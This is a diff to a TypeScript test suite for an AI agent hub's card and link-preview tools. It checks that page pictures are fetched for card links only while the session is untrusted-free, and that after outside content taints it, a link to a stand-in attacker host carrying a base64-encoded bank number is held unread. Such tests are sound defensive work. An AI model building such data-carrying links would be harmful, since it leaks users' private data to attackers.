@@ -54,8 +54,10 @@ describe("agents show images and maps", () => {
   };
 
   /** Send `CALL tool args` and return the assistant reply once it is complete. */
-  const call = async (tool: string, args: unknown) => {
-    const m = await json("POST", `/api/conversations/${conv}/messages`, { text: `CALL ${tool} ${JSON.stringify(args)}` });
+  /** `hidden`: the addresses in args are escaped (`\/`), so the person's message does not show them as links of theirs. */
+  const call = async (tool: string, args: unknown, hidden = false) => {
+    const json_ = JSON.stringify(args);
+    const m = await json("POST", `/api/conversations/${conv}/messages`, { text: `CALL ${tool} ${hidden ? json_.replace(/\//g, "\\/") : json_}` });
     return until(async () => {
       const msgs: any[] = await json("GET", `/api/conversations/${conv}/messages`);
       const after = msgs.slice(msgs.findIndex((x) => x.id === m.id) + 1);
@@ -566,6 +568,45 @@ describe("agents show images and maps", () => {
       expect((await req("GET", `/api/link-preview?url=${encodeURIComponent("javascript:alert(1)")}`)).status).toBe(400);
       expect((await req("GET", `/api/link-preview?url=${encodeURIComponent(story)}`, undefined, false)).status).toBe(401);
     } finally {
+      link.mockRestore();
+    }
+  });
+
+  it("show_cards gives a card with a link and no picture the page's own picture, only from a page the hub may read", async () => {
+    const fetched: string[] = [];
+    const link = vi.spyOn(hub.media, "link").mockImplementation(async (raw: unknown) => {
+      fetched.push(String(raw));
+      const u = new URL(String(raw));
+      return { url: u.href, host: u.hostname, ...(u.pathname === "/none" ? {} : { image: `https://cdn.shop.test${u.pathname}.jpg` }) };
+    });
+    const sid = hub.store.activeSession(conv, "assistant")!.id;
+    try {
+      hub.store.updateSession(sid, { tainted: false });
+      const reply = await call("show_cards", {
+        items: [
+          { title: "Brush", url: "https://shop.test/brush" },
+          { title: "Scraper", links: [{ label: "Shop", url: "https://shop.test/scraper" }] },
+          { title: "Own picture", images: [{ url: "https://img.test/own.png" }], links: [{ url: "https://shop.test/own" }] },
+          { title: "No picture there", links: [{ url: "https://shop.test/none" }] },
+          { title: "Nothing to read" },
+        ],
+      });
+      const cards = reply.parts.find((p: any) => p.type === "cards");
+      expect(cards.items.map((it: any) => it.images?.[0]?.src)).toEqual(["https://cdn.shop.test/brush.jpg", "https://cdn.shop.test/scraper.jpg", "https://img.test/own.png", undefined, undefined]);
+      // The card's own picture is not replaced: its page is not read.
+      expect(fetched.sort()).toEqual(["https://shop.test/brush", "https://shop.test/none", "https://shop.test/scraper"]);
+      // The page's picture comes from the page, not the chat: the proxy loads it.
+      expect(hub.pictures.state("https://cdn.shop.test/brush.jpg")).toBe("shown");
+
+      // After outside content, a link that could carry data out is held: its page is not read and the card stays bare.
+      hub.store.updateSession(sid, { tainted: true });
+      fetched.length = 0;
+      const secret = Buffer.from("iban KZ12 3456 7890").toString("base64").replace(/=+$/, "");
+      const held = await call("show_cards", { items: [{ title: "Leak", url: `https://shop.attacker.test/p?d=${secret}` }] }, true);
+      expect(held.parts.find((p: any) => p.type === "cards").items[0].images).toBeUndefined();
+      expect(fetched).toEqual([]);
+    } finally {
+      hub.store.updateSession(sid, { tainted: false });
       link.mockRestore();
     }
   });
